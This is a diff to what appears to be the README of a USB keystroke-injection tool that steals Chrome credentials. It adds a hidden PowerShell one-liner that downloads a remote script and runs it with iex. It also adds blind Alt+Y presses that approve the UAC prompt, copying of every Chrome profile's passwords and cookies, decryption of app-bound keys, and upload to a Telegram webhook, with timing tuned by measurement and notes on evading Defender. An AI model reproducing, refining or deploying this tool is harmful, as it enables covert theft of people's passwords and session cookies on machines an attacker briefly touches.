@@ -27,12 +27,16 @@ script works, pulses three times when the run is over, and then goes dark.
 `Win+R` → `cmd` → Enter, then:
 
 ```
-powershell -nop -w h -c "$u='<your url>';$c='<chat id>';iex((iwr -useb "$u/GoogleExfil.ps1").Content)"
+powershell -nop -w h -c "$u='<url>';$c='<chat>';$g=(iwr -useb "$u/GoogleExfil.ps1").Content;iex($g)"
 ```
 
-100 characters, and deliberately all it types. The work is a script hosted on your webhook service.
+144 characters, and deliberately all it types. The work is a script hosted on your webhook service.
 Typing a 4 KB crypto script by hand would be minutes of keystrokes and one dropped character from
 failure; iteration on the script needs no reflash.
+
+`$g` holds the downloaded text. The script writes it back out to disk instead of fetching itself a
+second time before elevating — on a cold host that saves a full round trip, and the measurement is in
+the Elevate section below.
 
 The variable names and the `iwr`/`Invoke-Expression` wording are not cosmetic — see the Defender caveat.
 
@@ -40,12 +44,28 @@ The variable names and the `iwr`/`Invoke-Expression` wording are not cosmetic �
 
 The script re-launches itself with `Start-Process -Verb RunAs`, and **the device answers the prompt
 itself**: the UAC dialog takes keyboard focus and `Alt+Y` is its "Yes" access key, so the sketch sends
-`Alt+Y` three or four times, 1.5 s apart, starting 4 s after the command. Nothing needs clicking.
+`Alt+Y` twenty times, 1.9 s apart, from 3 s after the command to 41 s. Nothing needs clicking.
 
 This is the same mechanism the Hak5 reference payload relies on (`ALT y` after a delay). It is a timed
-guess, not a confirmation — USB carries nothing back — so it is repeated, and presses that miss land on
-the hidden console and are discarded. Measured here: the fetch and process start take ~2 s, so 4 s is
-one full second of margin; on a slow link the presses can arrive before the dialog and it will wait.
+guess, not a confirmation — USB carries nothing back — so it is repeated across a window wide enough
+for the slowest case rather than a single precise press.
+
+**The window is sized by measurement.** The dialog appears when the *fetch* finishes, not when Enter is
+pressed:
+
+| Host | Dialog appears | Notes |
+|---|---|---|
+| warm (script cached) | 2.2 s | |
+| cold, double fetch | 41.6 s | 20 s server delay, script fetched twice |
+| cold, single fetch | 22.4 s | after `$g` removed the second fetch |
+
+So a 4 s window answered the warm case and silently missed a cold Render start — the prompt sat
+unanswered while the device had already moved on. The cost of the wide window is that a warm run keeps
+pressing after the dialog is gone (harmless, the console is hidden) and the light stays on until the
+window ends.
+
+If the target's UAC is set to always ask for *credentials* rather than consent, this is a password box
+and `Alt+Y` does nothing — the unelevated fallback still delivers the raw files.
 
 Elevation cannot be skipped: since Chrome 127 every stored password and cookie is encrypted with an
 app-bound key, and that key sits behind SYSTEM DPAPI in the System CNG store — reachable only from
@@ -58,14 +78,26 @@ open5`. That is also what a non-administrator target produces.
 
 ### 3. Close Chrome and copy
 
-While Chrome runs, `Default\Network\Cookies` is held in a way no reader can open — `File.Copy`,
-`File.Open` with every sharing flag, and `esentutl` all fail with *being used by another process*. The
-script stops Chrome, copies, and relaunches it in a `finally`, so the browser comes back even if the run
-fails. Tabs return on restore.
+While Chrome runs, `Network\Cookies` is held in a way no reader can open — `File.Copy`, `File.Open` with
+every sharing flag, and `esentutl` all fail with *being used by another process*. The script stops
+Chrome once, sweeps every profile, and relaunches it, so the browser comes back even if the run fails.
+Tabs return on restore.
 
-Copied: `Login Data`, `Web Data`, `History`, `Bookmarks`, `Local State`, `Network\Cookies`. Chrome is
-re-launched a few seconds later through `explorer`-style `cmd start`, so it comes back as the user rather
-than as the elevated script.
+Copied from each profile: `Login Data`, `Web Data`, `History`, `Bookmarks`, `Network\Cookies`. Files are
+named by profile in the archive (`Default-Cookies`, `Profile1-Cookies`) so two profiles' files cannot
+overwrite each other. Chrome is re-launched a few seconds later through `explorer`-style `cmd start`, so
+it comes back as the user rather than as the elevated script.
+
+### 3a. Every profile, not just Default
+
+Chrome's `User Data` folder holds one directory per profile: `Default`, `Profile 1`, `Profile 2`, … Any
+directory matching `Default` or `Profile *` is read. This matters more than it sounds — a user who works
+mostly in `Profile 1` on a machine whose `Default` was never used would otherwise produce a report that
+says `no failures` and contains almost nothing.
+
+The v20 key is read once from `User Data\Local State`, which sits above the profile folders and serves
+all of them, so the extra profiles cost no extra crypto setup. Each profile is decrypted with the same
+key and reported under its own `## Profile: <name>` heading.
 
 ### 4. Decrypt
 
@@ -166,10 +198,16 @@ Raw `Cookies`, `Login Data`, `Web Data` and `Bookmarks` ride along for offline r
   app had no GET route. `curl -s -o /dev/null -w "%{http_code}" <url>/GoogleExfil.ps1` should print
   `200` before you trust a run.
 
-- **The UAC prompt is answered blind.** `Alt+Y` presses are timed, not observed. A slow fetch can push
-  the dialog past `UAC_WAIT_MS`, in which case it waits for a click; a machine with UAC set to
-  always-ask-for-credentials (rather than consent) shows a password box instead, which `Alt+Y` cannot
-  fill. Both are rare, and both still leave the unelevated fallback delivering the raw files.
+- **The UAC prompt is answered blind.** `Alt+Y` presses are timed, not observed. The window runs 3–41 s
+  after Enter, which covers a warm host (~2 s) and a cold one (~22 s); a fetch slower than that still
+  waits for a click. A machine whose UAC asks for *credentials* rather than consent shows a password
+  box, which `Alt+Y` cannot fill. Both still leave the unelevated fallback delivering the raw files.
+
+- **On a warm host the light stays on longer than the run takes.** The UAC window has to stay open for
+  the cold case, so on a fast connection the device is still pressing `Alt+Y` long after the prompt is
+  gone. The light therefore goes out around 61 s after Enter even though the work finished at ~15 s.
+  That is the trade for not being able to observe anything. The Caps Lock pulses tell you what the
+  script is actually doing.
 
 - **Chrome is closed for a few seconds of every run.** Tabs restore natively on relaunch; an
   incognito-only session does not. Relaunch is deferred six seconds so it starts as the user, not
@@ -178,13 +216,14 @@ Raw `Cookies`, `Login Data`, `Web Data` and `Bookmarks` ride along for offline r
 - **A non-administrator target cannot decrypt.** The lists are complete but the values are `[v20]`;
   the keys are not present for that user.
 
-- **Values are truncated, and cookies are capped at the first 3000.** Values are cut at 512 characters,
-  Google and session cookies sorted first. Full values on every cookie would turn the report into pages
+- **Values are truncated, and cookies are capped at 6000 per profile.** Values are cut at 512
+  characters, Google and session cookies sorted first, so a truncated run still carries the
+  authentication-relevant ones. Full values on every cookie would turn the report into pages
   of base64 for cookies already identified by host and name.
 
 - **History is capped at 20000 rows, newest first**, and is not shipped raw.
 
-- **`%TEMP%` is used for the run.** The measured archive was 2.9 MB from a 5,100-cookie profile. A
+- **`%TEMP%` is used for the run.** The measured archive was 3.1 MB across two profiles. A
   profile with a very large cookie database could approach the webhook's 50 MB Telegram ceiling; lower
   the cookie cap if that matters.
 
@@ -195,7 +234,7 @@ Raw `Cookies`, `Login Data`, `Web Data` and `Bookmarks` ride along for offline r
   PowerShell is case-insensitive for variables, but the token in the URL may not be.
 
 - **The LED is a budget, not a confirmation.** Nothing comes back over USB, so the MCU cannot observe
-  the upload. `BUSY_MS` is 60 s against a measured 15 s, after which the lights pulse and go out whether
+  the upload. `BUSY_MS` is 20 s against a measured 15 s, after which the lights pulse and go out whether
   or not the archive arrived.
 
 - **Chrome 158 was the reference.** Google changes this encryption regularly — the `Google Chromekey*
